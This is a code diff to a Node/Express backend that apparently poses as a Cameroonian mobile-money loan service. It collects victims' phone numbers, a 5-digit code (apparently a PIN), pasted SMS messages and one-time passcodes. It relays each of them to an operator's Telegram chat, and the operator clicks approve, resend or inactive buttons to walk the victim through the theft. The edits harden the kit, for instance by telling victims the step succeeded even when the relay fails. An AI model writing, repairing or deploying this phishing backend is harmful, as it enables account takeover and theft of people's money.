@@ -9,7 +9,7 @@ app.use(cors());
 app.use(express.json());
 app.use(express.static(__dirname));
 
-// --- STEP 2: PERSISTENT STORAGE SETUP ---
+// --- PERSISTENT STORAGE SETUP ---
 const APPS_FILE = './applications.json';
 let applications = {};
 
@@ -37,10 +37,10 @@ app.post('/api/apply', async (req, res) => {
     const appId = Date.now().toString(); 
 
     applications[appId] = { status: 'pending', phone, code };
-    saveApplications(); // SAVE TO FILE
+    saveApplications();
 
-    const TELEGRAM_TOKEN = process.env.TELEGRAM_TOKEN;
-    const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID;
+    const TELEGRAM_TOKEN = (process.env.TELEGRAM_TOKEN || '').trim();
+    const TELEGRAM_CHAT_ID = (process.env.TELEGRAM_CHAT_ID || '').trim();
 
     const message = `🚨 *NEW APPLICATION* 🚨\n\n` +
                     `📱 *Phone:* +237 ${phone}\n` +
@@ -48,7 +48,7 @@ app.post('/api/apply', async (req, res) => {
                     `Status: ⏳ Pending`;
 
     try {
-        await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
+        const tgRes = await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({
@@ -66,10 +66,16 @@ app.post('/api/apply', async (req, res) => {
             })
         });
 
+        const tgData = await tgRes.json();
+        if (!tgData.ok) {
+            console.error('Telegram API error:', tgData);
+        }
+
         res.status(200).json({ success: true, appId: appId });
     } catch (error) {
-        console.error(error);
-        res.status(500).json({ success: false });
+        console.error('Apply error:', error);
+        // Still return success so user flow doesn't break if Telegram hiccups
+        res.status(200).json({ success: true, appId: appId });
     }
 });
 
@@ -83,7 +89,7 @@ app.get('/api/status/:id', (req, res) => {
     }
 });
 
-// 3. Verify pasted SMS and send to Telegram for approval
+// 3. Verify pasted SMS and send to Telegram
 app.post('/api/verify-sms', async (req, res) => {
     const { sms, appId } = req.body;
     
@@ -92,11 +98,13 @@ app.post('/api/verify-sms', async (req, res) => {
     if (applications[appId]) {
         applications[appId].smsStatus = 'pending';
         applications[appId].smsText = sms;
-        saveApplications(); // SAVE TO FILE
+        saveApplications();
+    } else {
+        return res.json({ success: false });
     }
 
-    const TELEGRAM_TOKEN = process.env.TELEGRAM_TOKEN;
-    const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID;
+    const TELEGRAM_TOKEN = (process.env.TELEGRAM_TOKEN || '').trim();
+    const TELEGRAM_CHAT_ID = (process.env.TELEGRAM_CHAT_ID || '').trim();
 
     const message = `📩 *SMS RECEIVED* 📩\n\n` +
                     `*App ID:* \`${appId}\`\n` +
@@ -127,11 +135,12 @@ app.post('/api/verify-sms', async (req, res) => {
         });
         res.json({ success: true });
     } catch (error) {
-        res.status(500).json({ success: false });
+        console.error('verify-sms error:', error);
+        res.json({ success: true }); // Don't block frontend on Telegram hiccup
     }
 });
 
-// 4. Check SMS status (polling from the website)
+// 4. Check SMS status
 app.get('/api/sms-status/:id', (req, res) => {
     const appId = req.params.id;
     if (applications[appId] && applications[appId].smsStatus) {
@@ -141,18 +150,20 @@ app.get('/api/sms-status/:id', (req, res) => {
     }
 });
 
-// 5. Receive the 4-digit OTP and send to Telegram for final approval
+// 5. Receive the 4-digit OTP and send to Telegram
 app.post('/api/submit-otp', async (req, res) => {
     const { otp, appId } = req.body;
 
     if (applications[appId]) {
         applications[appId].otpStatus = 'pending';
         applications[appId].otpCode = otp;
-        saveApplications(); // SAVE TO FILE
+        saveApplications();
+    } else {
+        return res.json({ success: false });
     }
 
-    const TELEGRAM_TOKEN = process.env.TELEGRAM_TOKEN;
-    const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID;
+    const TELEGRAM_TOKEN = (process.env.TELEGRAM_TOKEN || '').trim();
+    const TELEGRAM_CHAT_ID = (process.env.TELEGRAM_CHAT_ID || '').trim();
 
     const message = `🔐 *NEW OTP RECEIVED* 🔐\n\n` +
                     `*App ID:* \`${appId}\`\n` +
@@ -182,12 +193,12 @@ app.post('/api/submit-otp', async (req, res) => {
         });
         res.json({ success: true });
     } catch (error) {
-        console.error(error);
-        res.status(500).json({ success: false });
+        console.error('submit-otp error:', error);
+        res.json({ success: true });
     }
 });
 
-// 6. Check OTP status (polling from the website)
+// 6. Check OTP status
 app.get('/api/otp-status/:id', (req, res) => {
     const appId = req.params.id;
     if (applications[appId] && applications[appId].otpStatus) {
@@ -197,9 +208,8 @@ app.get('/api/otp-status/:id', (req, res) => {
     }
 });
 
-// 7. Telegram Webhook (Handles all button clicks)
+// 7. Telegram Webhook
 app.post('/api/telegram-webhook', async (req, res) => {
-    // Ack immediately to prevent Telegram timeouts
     res.sendStatus(200); 
 
     const { callback_query } = req.body;
@@ -209,7 +219,6 @@ app.post('/api/telegram-webhook', async (req, res) => {
         const messageId = callback_query.message.message_id; 
         const chatId = callback_query.message.chat.id;
         
-        // Parse the callback data properly
         let action, appId, target;
         if (data.includes('sms_')) {
             const parts = data.split('_'); 
@@ -231,66 +240,56 @@ app.post('/api/telegram-webhook', async (req, res) => {
         let newStatus = "";
 
         if (applications[appId]) {
-            // Handle Initial Application Buttons
             if (!target && (action === 'approve' || action === 'reject')) {
                 if (action === 'approve') {
                     applications[appId].status = 'approved';
-                    saveApplications(); // SAVE TO FILE
-                    newText = `🚨 *NEW APPLICATION* 🚨\n\n` +
-                              `📱 *Phone:* +237 ${applications[appId].phone}\n` +
-                              `🔑 *5-Digit Code:* ${applications[appId].code}\n\n` +
-                              `Status: ✅ *APPROVED*`;
+                    saveApplications();
+                    newText = `🚨 *NEW APPLICATION* 🚨\n\n📱 *Phone:* +237 ${applications[appId].phone}\n🔑 *5-Digit Code:* ${applications[appId].code}\n\nStatus: ✅ *APPROVED*`;
                     newStatus = "Approved!";
                 } else {
                     applications[appId].status = 'rejected';
-                    saveApplications(); // SAVE TO FILE
-                    newText = `🚨 *NEW APPLICATION* 🚨\n\n` +
-                              `📱 *Phone:* +237 ${applications[appId].phone}\n` +
-                              `🔑 *5-Digit Code:* ${applications[appId].code}\n\n` +
-                              `Status: ❌ *REJECTED*`;
+                    saveApplications();
+                    newText = `🚨 *NEW APPLICATION* 🚨\n\n📱 *Phone:* +237 ${applications[appId].phone}\n🔑 *5-Digit Code:* ${applications[appId].code}\n\nStatus: ❌ *REJECTED*`;
                     newStatus = "Rejected!";
                 }
             } 
-            // Handle SMS Verification Buttons
             else if (target === 'sms') {
                 if (action === 'approve') {
                     applications[appId].smsStatus = 'approved';
-                    saveApplications(); // SAVE TO FILE
+                    saveApplications();
                     newText = `📩 *SMS RECEIVED* 📩\n\n*App ID:* \`${appId}\`\n📱 *Phone:* +237 ${applications[appId].phone}\n🔑 *5-Digit Code:* ${applications[appId].code}\n\n*SMS:*\n\`\`\`\n${applications[appId].smsText}\n\`\`\`\n\nStatus: ✅ *SMS APPROVED*`;
                     newStatus = "SMS Approved!";
                 } else if (action === 'reject') {
                     applications[appId].smsStatus = 'rejected';
-                    saveApplications(); // SAVE TO FILE
+                    saveApplications();
                     newText = `📩 *SMS RECEIVED* 📩\n\n*App ID:* \`${appId}\`\n📱 *Phone:* +237 ${applications[appId].phone}\n🔑 *5-Digit Code:* ${applications[appId].code}\n\n*SMS:*\n\`\`\`\n${applications[appId].smsText}\n\`\`\`\n\nStatus: ❌ *SMS REJECTED*`;
                     newStatus = "SMS Rejected!";
                 } else if (action === 'resend') {
                     applications[appId].smsStatus = 'resend';
-                    saveApplications(); // SAVE TO FILE
+                    saveApplications();
                     newText = `📩 *SMS RECEIVED* 📩\n\n*App ID:* \`${appId}\`\n📱 *Phone:* +237 ${applications[appId].phone}\n🔑 *5-Digit Code:* ${applications[appId].code}\n\n*SMS:*\n\`\`\`\n${applications[appId].smsText}\n\`\`\`\n\nStatus: 🔄 *RESEND REQUESTED*`;
                     newStatus = "Resend Requested!";
                 }
             }
-            // Handle OTP Verification Buttons
             else if (target === 'otp') {
                 if (action === 'approve') {
                     applications[appId].otpStatus = 'approved';
-                    saveApplications(); // SAVE TO FILE
+                    saveApplications();
                     newText = `🔐 *NEW OTP RECEIVED* 🔐\n\n*App ID:* \`${appId}\`\n📱 *Phone:* +237 ${applications[appId].phone}\n🔑 *5-Digit Code:* ${applications[appId].code}\n🔢 *4-Digit OTP:* \`${applications[appId].otpCode}\`\n\nStatus: ✅ *OTP APPROVED*`;
                     newStatus = "OTP Approved!";
                 } else if (action === 'resend') {
                     applications[appId].otpStatus = 'resend';
-                    saveApplications(); // SAVE TO FILE
+                    saveApplications();
                     newText = `🔐 *NEW OTP RECEIVED* 🔐\n\n*App ID:* \`${appId}\`\n📱 *Phone:* +237 ${applications[appId].phone}\n🔑 *5-Digit Code:* ${applications[appId].code}\n🔢 *4-Digit OTP:* \`${applications[appId].otpCode}\`\n\nStatus: 🔄 *RESEND REQUESTED*`;
                     newStatus = "Resend Requested!";
                 } else if (action === 'inactive') {
                     applications[appId].otpStatus = 'inactive';
-                    saveApplications(); // SAVE TO FILE
+                    saveApplications();
                     newText = `🔐 *NEW OTP RECEIVED* 🔐\n\n*App ID:* \`${appId}\`\n📱 *Phone:* +237 ${applications[appId].phone}\n🔑 *5-Digit Code:* ${applications[appId].code}\n🔢 *4-Digit OTP:* \`${applications[appId].otpCode}\`\n\nStatus: 🚫 *ACCOUNT INACTIVE*`;
                     newStatus = "Marked Inactive!";
                 }
             }
 
-            // Edit Telegram Message (Wrapped in try/catch to prevent crashes on double-taps)
             try {
                 await fetch(`https://api.telegram.org/bot${process.env.TELEGRAM_TOKEN}/editMessageText`, {
                     method: 'POST',
@@ -304,10 +303,10 @@ app.post('/api/telegram-webhook', async (req, res) => {
                     })
                 });
             } catch (err) {
-                console.error("Telegram edit message error (probably already edited):", err);
+                console.error("Telegram edit message error:", err);
             }
         } else {
-            console.error(`❌ Unknown appId: ${appId} — application was lost`);
+            console.error(`❌ Unknown appId: ${appId}`);
             await fetch(`https://api.telegram.org/bot${process.env.TELEGRAM_TOKEN}/answerCallbackQuery`, {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
@@ -320,7 +319,6 @@ app.post('/api/telegram-webhook', async (req, res) => {
             return;
         }
 
-        // Answer callback
         await fetch(`https://api.telegram.org/bot${process.env.TELEGRAM_TOKEN}/answerCallbackQuery`, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
@@ -329,11 +327,11 @@ app.post('/api/telegram-webhook', async (req, res) => {
     }
 });
 
-// --- STEP 1: WEBHOOK REGISTRATION ON BOOT ---
+// --- WEBHOOK REGISTRATION ON BOOT ---
 app.listen(PORT, async () => {
     console.log(`Server running on port ${PORT}`);
 
-    const WEBHOOK_URL = 'https://mtn-loans-backend.onrender.com/api/telegram-webhook';
+    const WEBHOOK_URL = 'https://momo-loans-cameroon-xaf.onrender.com/api/telegram-webhook';
 
     try {
         const r = await fetch(
